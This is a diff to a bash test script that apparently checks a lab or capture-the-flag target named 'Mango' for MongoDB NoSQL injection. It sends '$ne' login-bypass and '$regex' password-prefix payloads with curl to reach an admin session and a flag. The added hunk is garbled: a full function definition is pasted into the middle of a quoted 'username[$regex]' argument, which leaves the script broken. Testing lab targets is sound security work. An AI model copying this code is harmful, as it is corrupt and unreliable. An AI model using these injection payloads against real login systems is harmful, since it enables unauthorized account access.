@@ -25,6 +25,58 @@ curl -fsS -b "$ne_jar" -H 'Host: staging-order.mango.ttp' \
     "$target/home.php" > "$tmp/ne-bypass.home"
 grep -q 'Under Plantation' "$tmp/ne-bypass.home"
 
+# A username-scoped $regex plus password $ne bypass reaches the admin record
+# deterministically, without depending on MongoDB's natural cursor order.
+admin_jar="$tmp/admin-ne.cookies"
+admin_headers="$tmp/admin-ne.headers"
+admin_body="$tmp/admin-ne.body"
+admin_status="$(curl -sS -D "$admin_headers" -o "$admin_body" -w '%{http_code}' \
+    -c "$admin_jar" -b "$admin_jar" \
+    -H 'Host: staging-order.mango.ttp' \
+    --data-urlencode 'username[$regex]=^adminlogin_with_regex() {
+    local label="$1"
+    local pattern="$2"
+    local expected="$3"
+    local jar="$tmp/$label.cookies"
+    local headers="$tmp/$label.headers"
+    local body="$tmp/$label.body"
+
+    local status
+    status="$(curl -sS -D "$headers" -o "$body" -w '%{http_code}' \
+        -c "$jar" -b "$jar" \
+        -H 'Host: staging-order.mango.ttp' \
+        --data-urlencode 'username=admin' \
+        --data-urlencode "password[$regex]=$pattern" \
+        --data-urlencode 'login=login' \
+        "$target/")"
+
+    if [[ "$expected" == "success" ]]; then
+        test "$status" = "302"
+        grep -qi '^Location: home.php' "$headers"
+        curl -fsS -b "$jar" -H 'Host: staging-order.mango.ttp' \
+            "$target/home.php" | grep -Fq "$web_flag"
+    else
+        test "$status" = "200"
+        ! grep -qi '^Location: home.php' "$headers"
+    fi
+}
+
+regex='$regex'
+login_with_regex "regex-match" '^t9K' "success"
+login_with_regex "regex-miss" '^not-a-prefix' "failure"
+
+echo 'Mango MongoDB $ne cursor bypass and $regex behavior passed'
+ \
+    --data-urlencode 'password[$ne]=not-a-password' \
+    --data-urlencode 'login=login' \
+    "$target/")"
+test "$admin_status" = "302"
+grep -qi '^Location: home.php' "$admin_headers"
+curl -fsS -b "$admin_jar" -H 'Host: staging-order.mango.ttp' \
+    "$target/home.php" > "$tmp/admin-ne.home"
+grep -q 'Under Plantation' "$tmp/admin-ne.home"
+grep -Fq "$web_flag" "$tmp/admin-ne.home"
+
 login_with_regex() {
     local label="$1"
     local pattern="$2"
